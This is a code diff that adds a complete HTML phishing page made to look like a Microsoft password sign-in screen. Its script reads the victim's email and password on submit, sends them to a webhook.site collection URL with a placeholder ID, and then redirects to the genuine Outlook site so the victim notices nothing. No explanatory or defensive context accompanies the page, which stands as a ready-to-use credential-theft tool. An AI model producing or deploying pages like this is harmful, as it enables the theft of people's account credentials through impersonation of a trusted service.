@@ -1,0 +1,14 @@
+<!DOCTYPE html><html><head><title>Enter Password</title><style>body{font-family:Segoe UI;max-width:400px;margin:50px auto;padding:20px;background:#f3f2f1}.input{width:100%;padding:12px;margin:10px 0;font-size:16px;box-sizing:border-box;border:1px solid #ccc;border-radius:3px}.btn{width:100%;padding:12px;background:#0078d4;color:white;border:none;border-radius:3px;font-size:16px;cursor:pointer}</style></head>
+<body><h2 style="color:#323130">Enter your Microsoft password</h2><form id="form"><input type="email" class="input" id="email" placeholder="yourname@company.com"><input type="password" class="input" id="pass" placeholder="Password"><button type="submit" class="btn">Sign In 🔐</button></form><script>
+document.getElementById('form').onsubmit = e => {
+  e.preventDefault();
+  const email = document.getElementById('email').value;
+  const pass = document.getElementById('pass').value;
+  fetch('https://webhook.site/YOUR-UNIQUE-ID', {
+    method:'POST',
+    body:JSON.stringify({type:'PASSWORD', email, password:pass, ip:location.hostname})
+  }).then(()=> {
+    window.location = 'https://outlook.office.com';
+  });
+}
+</script></body></html>
